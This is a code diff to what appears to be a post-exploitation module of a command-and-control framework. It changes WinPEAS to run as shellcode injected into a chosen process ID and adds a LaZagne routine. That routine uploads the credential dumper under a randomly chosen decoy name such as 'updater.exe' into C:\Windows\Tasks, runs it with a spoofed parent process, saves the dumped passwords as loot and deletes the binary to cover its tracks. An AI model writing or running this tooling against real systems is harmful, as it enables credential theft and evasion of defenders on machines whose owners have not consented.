@@ -7,12 +7,15 @@ via python_module command type: collection.collect_ps_history, etc.
 """
 
 import os
+import random
 from pathlib import Path
 
 from .base import (
     BaseOperation, save_loot_file, extract_download_data,
     execute_assembly_inprocess, execute_assembly_sacrificial,
-    resolve_ppid, parse_process_params,
+    upload_overwrite, execute_long,
+    parse_process_params, parse_execute_params, resolve_ppid,
+    parse_shellcode_params, resolve_shellcode_pid,
 )
 from .armory import get_script_path
 
@@ -327,17 +330,14 @@ async def run_winpeas(op_id: str, session_id: str, params: dict):
     agent_data = winpeas_path.read_bytes()
     op.log(f"Loaded WinPEAS ({len(agent_data)} bytes) from {winpeas_path.name}")
 
-    # Parse process spoofing parameters
-    proc = parse_process_params(params)
-    ppid = await resolve_ppid(session, proc["ppid"])
-    proc_args_str = " ".join(proc["process_args"])
-    op.log(f"Process config: {proc['process']} {proc_args_str} (PPID: {proc['ppid']} -> {ppid or 'none'})")
-
     # --- execute-shellcode path: single fire-and-forget ---
     if exec_method == "execute-shellcode":
-        op.log(f"[*] execute-shellcode -- {winpeas_path.name}")
+        sc_cfg = parse_shellcode_params(params)
+        shellcode_pid = await resolve_shellcode_pid(session, sc_cfg["shellcode_pid"])
+        op.log(f"Shellcode config: target {sc_cfg['shellcode_pid'] or '(self)'} -> PID {shellcode_pid}")
+        op.log(f"[*] execute-shellcode -p {shellcode_pid} -- {winpeas_path.name}")
         try:
-            await session.execute_shellcode(data=agent_data, rwx=False, pid=0)
+            await session.execute_shellcode(data=agent_data, rwx=False, pid=shellcode_pid)
             op.log("WinPEAS launched via execute-shellcode (output not captured)")
         except Exception as e:
             op.log(f"execute-shellcode failed: {e}", level="error")
@@ -348,6 +348,12 @@ async def run_winpeas(op_id: str, session_id: str, params: dict):
         return
 
     # --- execute-assembly path ---
+    # Resolve process spoofing config
+    proc_cfg = parse_process_params(params)
+    ppid = await resolve_ppid(session, proc_cfg["ppid"])
+    proc_args_str = " ".join(proc_cfg["process_args"])
+    op.log(f"Process config: {proc_cfg['process']} {proc_args_str} (PPID: {proc_cfg['ppid']} -> {ppid or 'none'})")
+
     # Parse requested checks; if empty, run everything.
     requested = [a for a in raw_arguments.split() if a.lower() != "quiet"]
     if not requested:
@@ -365,7 +371,7 @@ async def run_winpeas(op_id: str, session_id: str, params: dict):
         await _run_winpeas_pass(
             op, session, agent_data, winpeas_path.name, normal_args,
             timeout=600, label="main", outputs=outputs, in_process=False,
-            process=proc["process"], ppid=ppid, process_args=proc["process_args"],
+            process=proc_cfg["process"], ppid=ppid, process_args=proc_cfg["process_args"],
         )
 
     # 2) Run in-process-only checks separately via --in-process (windowscreds etc.)
@@ -374,7 +380,7 @@ async def run_winpeas(op_id: str, session_id: str, params: dict):
         await _run_winpeas_pass(
             op, session, agent_data, winpeas_path.name, inproc_args,
             timeout=600, label="in-process", outputs=outputs, in_process=True,
-            process=proc["process"], ppid=ppid, process_args=proc["process_args"],
+            process=proc_cfg["process"], ppid=ppid, process_args=proc_cfg["process_args"],
         )
 
     # --- Combine outputs into a single loot entry ---
@@ -402,7 +408,6 @@ async def run_winpeas(op_id: str, session_id: str, params: dict):
                 session, assembly=agent_data,
                 arguments="fileanalysis searchpf quiet",
                 timeout=1800,
-                process=proc["process"], ppid=ppid, process_args=proc["process_args"],
             )
             fa_output = result.Output.decode("utf-8", errors="replace") if result.Output else ""
             if fa_output:
@@ -485,3 +490,94 @@ def _combine_winpeas_outputs(outputs: list[str]) -> str:
             parts.append(stripped)
 
     return "\n".join(parts)
+
+
+# Innocuous-looking filenames for upload-execute-remove operations
+_DISGUISE_NAMES = [
+    "nature.exe", "settings.exe", "preferences.exe", "updater.exe",
+    "helper.exe", "config.exe", "optimize.exe", "cleanup.exe",
+    "support.exe", "migrate.exe", "repair.exe", "health.exe",
+]
+
+
+async def run_lazagne(op_id: str, session_id: str, params: dict):
+    """Upload LaZagne to target, execute it, capture output, then remove.
+
+    Parameters (from action template):
+        filepath: Path to the LaZagne binary on the operator machine
+        arguments: Arguments to pass to LaZagne (default: "all")
+    """
+    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    session = await op.get_session()
+
+    filepath = params.get("filepath", "").strip()
+    arguments = params.get("arguments", "all").strip()
+
+    if not filepath:
+        op.log("No LaZagne binary path specified", level="error")
+        return
+
+    local_path = Path(filepath)
+    if not local_path.exists():
+        op.log(f"LaZagne binary not found: {local_path}", level="error")
+        return
+
+    binary_data = local_path.read_bytes()
+    op.log(f"Loaded LaZagne ({len(binary_data)} bytes) from {local_path.name}")
+
+    # Resolve execute config (ppid only for execute method)
+    exec_cfg = parse_execute_params(params)
+    ppid = await resolve_ppid(session, exec_cfg["ppid"])
+    op.log(f"Execute config: PPID {exec_cfg['ppid']} -> {ppid or 'none'}")
+
+    # Pick a random innocuous filename for the upload
+    remote_name = random.choice(_DISGUISE_NAMES)
+    remote_dir = "C:\\Windows\\Tasks"
+    remote_path = f"{remote_dir}\\{remote_name}"
+
+    # Step 1: Upload
+    op.log_cmd("upload", local_path.name, dest=remote_path)
+    try:
+        await upload_overwrite(session, remote_path, binary_data)
+        op.log(f"Uploaded {local_path.name} as {remote_path}")
+    except Exception as e:
+        op.log(f"Upload failed: {e}", level="error")
+        return
+
+    # Step 2: Execute
+    arg_list = arguments.split()
+    op.log(f"[*] execute -- {remote_path} {arguments}")
+    try:
+        result = await execute_long(
+            session, remote_path, arg_list,
+            output=True, timeout=120, ppid=ppid,
+        )
+        stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
+        stderr = result.Stderr.decode("utf-8", errors="replace") if result.Stderr else ""
+
+        if stdout.strip():
+            local_file = save_loot_file(op.op_id, op.session_id, "lazagne_output.txt", stdout.encode())
+            op.store_loot(
+                "credentials",
+                "LaZagne Results",
+                file_path=local_file,
+                description=f"LaZagne credential dump ({arguments})",
+                size_bytes=len(stdout),
+            )
+            op.log(f"LaZagne output collected ({len(stdout)} bytes)")
+        else:
+            op.log("LaZagne produced no stdout output", level="warn")
+
+        if stderr.strip():
+            op.log(f"LaZagne stderr: {stderr.strip()}", level="warn")
+
+    except Exception as e:
+        op.log(f"LaZagne execution failed: {e}", level="error")
+
+    # Step 3: Remove binary from target
+    try:
+        op.log(f"[*] rm -- {remote_path}")
+        await session.rm(remote_path)
+        op.log(f"Removed {remote_path}")
+    except Exception:
+        op.log(f"Could not clean up {remote_path}", level="warn")
